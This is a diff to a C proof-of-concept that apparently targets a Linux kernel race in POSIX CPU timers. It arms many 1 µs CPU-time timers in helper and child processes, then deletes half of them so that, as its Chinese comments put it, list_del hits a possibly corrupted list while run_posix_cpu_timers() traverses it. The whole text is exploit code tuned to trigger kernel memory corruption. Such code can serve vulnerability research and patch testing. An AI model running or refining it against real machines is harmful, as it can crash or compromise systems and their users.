@@ -83,15 +83,22 @@ static int helper_body(unsigned long handle, int delay_us, const char *tag) {
     struct sigevent sev;
     memset(&sev, 0, sizeof(sev));
     sev.sigev_notify = SIGEV_NONE;
-    timer_t t = 0;
-    if (timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &t) == 0) {
-        struct itimerspec its;
-        memset(&its, 0, sizeof(its));
-        its.it_value.tv_nsec = 1000;
-        timer_settime(t, 0, &its, NULL);
+    timer_t ts[64];
+    int n = env_on("ARM_N2", 8);
+    if (n > 64) n = 64;
+    for (int i = 0; i < n; i++) {
+        ts[i] = 0;
+        if (timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &ts[i]) == 0) {
+            struct itimerspec its;
+            memset(&its, 0, sizeof(its));
+            its.it_value.tv_nsec = 1000;
+            its.it_interval.tv_nsec = 1000;
+            timer_settime(ts[i], 0, &its, NULL);
+        }
     }
-    burn_cpu_ms(300);
-    if (t) timer_delete(t);
+    for (int i = 0; i < n / 2; i++) if (ts[i]) timer_delete(ts[i]);   /* 立刻删一半：list_del 落在可能已损坏的链表上 */
+    burn_cpu_ms(200);                                                 /* 逼 run_posix_cpu_timers() 遍历 */
+    for (int i = n / 2; i < n; i++) if (ts[i]) timer_delete(ts[i]);
     fprintf(stderr, "[64560][%s] done\n", tag);
     return 0;
 }
@@ -133,18 +140,23 @@ static int child_attempt(int delay_us) {
     memset(&sev, 0, sizeof(sev));
     sev.sigev_notify = SIGEV_NONE;
 
+    int arm = env_on("ARM_N", 8);
+    if (arm > 64) arm = 64;
     timer_t t = 0;
-    errno = 0;
-    int r = timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &t);
-    if (r != 0) {
-        fprintf(stderr, "[64560][child] timer_create failed errno=%d\n", errno);
-        _exit(112);
+    for (int i = 0; i < arm; i++) {
+        timer_t x = 0;
+        if (timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &x) != 0) {
+            fprintf(stderr, "[64560][child] timer_create failed errno=%d (i=%d)\n", errno, i);
+            break;
+        }
+        struct itimerspec its;
+        memset(&its, 0, sizeof(its));
+        its.it_value.tv_nsec = 1000;
+        its.it_interval.tv_nsec = 1000;
+        timer_settime(x, 0, &its, NULL);
+        if (!t) t = x;
     }
-    struct itimerspec its;
-    memset(&its, 0, sizeof(its));
-    its.it_value.tv_nsec = 1000;
-    its.it_interval.tv_nsec = 1000;
-    timer_settime(t, 0, &its, NULL);
+    if (!t) _exit(112);
 
     pthread_t th;
     struct exec_arg a = { .handle = (unsigned long)t, .delay_us = delay_us };
